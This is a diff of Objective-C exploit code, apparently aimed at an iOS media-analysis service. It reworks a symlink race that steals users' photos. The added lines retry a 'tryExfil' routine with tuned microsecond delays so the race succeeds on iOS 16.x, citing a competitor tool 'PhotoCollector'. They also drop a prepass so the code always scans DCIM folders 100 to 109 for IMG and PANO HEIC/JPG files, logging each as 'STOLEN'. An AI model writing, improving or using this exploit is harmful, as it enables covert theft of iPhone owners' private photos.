@@ -884,12 +884,19 @@ const char *MediaAnalysisRaceSummary(void) { return gMADSummary; }
                             [NSString stringWithFormat:@"sym_%@", tag]];
                         NSString *racePath = [tmp stringByAppendingPathComponent:
                             [NSString stringWithFormat:@"race_%@", tag]];
-                        if ([self tryExfil:target racePath:racePath symlinkPath:symlinkPath decoyData:decoyData delay:0]) {
-                            got = YES;
-                            @synchronized (self) { hits += 1; _hits += 1; }
-                            [self log:[NSString stringWithFormat:@"[MAD] STOLEN %@", name]];
-                            break;
+                        // 2026-12-29: 恢复延迟循环（竞品 PhotoCollector 同款）：symlink race 在 16.x 上
+                        // delay=0 不中，要 5~120us 的微延迟才能命中 → 之前 delay:0 导致 hits=0。
+                        NSArray<NSNumber *> *delays = @[@0, @5, @10, @20, @30, @50, @80, @120];
+                        for (NSNumber *dn in delays) {
+                            @synchronized (self) { if (scannedTotal) (*scannedTotal)++; }
+                            if ([self tryExfil:target racePath:racePath symlinkPath:symlinkPath decoyData:decoyData delay:(useconds_t)[dn unsignedIntValue]]) {
+                                got = YES;
+                                @synchronized (self) { hits += 1; _hits += 1; }
+                                [self log:[NSString stringWithFormat:@"[MAD] STOLEN %@", name]];
+                                break;
+                            }
                         }
+                        if (got) break;
                     }
                 }
             }
@@ -934,15 +941,9 @@ const char *MediaAnalysisRaceSummary(void) { return gMADSummary; }
     BOOL aborted = NO;
 
     for (int folder = 100; folder <= 109 && !aborted; folder++) {
-        int ppMax = 0;
-        int ppHits = [self prepassFolder:folder tmp:tmp decoy:decoyData maxHit:&ppMax];
-        if (ppHits == 0) {
-            [self log:[NSString stringWithFormat:
-                @"[MAD] dir %d: prepass found no files; skipped", folder]];
-            continue;
-        }
-        int capA = ppMax > 300 ? ppMax : 300;
-        if (capA > 3000) capA = 3000;
+        // 2026-12-29: 不再用 prepass 提前跳过目录（prepass 只试 delay=0，16.x 上会全灭）。
+        // 改成竞品 PhotoCollector 的固定 phase：IMG_%04d HEIC/JPG 1-300、IMG_E/PANO 1-120。
+        int capA = 300;
         NSArray<NSDictionary *> *phases = @[
             @{@"prefixes": @[@"IMG_%04d"], @"exts": @[@"HEIC", @"JPG"], @"cap": @(capA)},
             @{@"prefixes": @[@"IMG_E%04d", @"PANO_%04d"], @"exts": @[@"HEIC", @"JPG"], @"cap": @(120)},
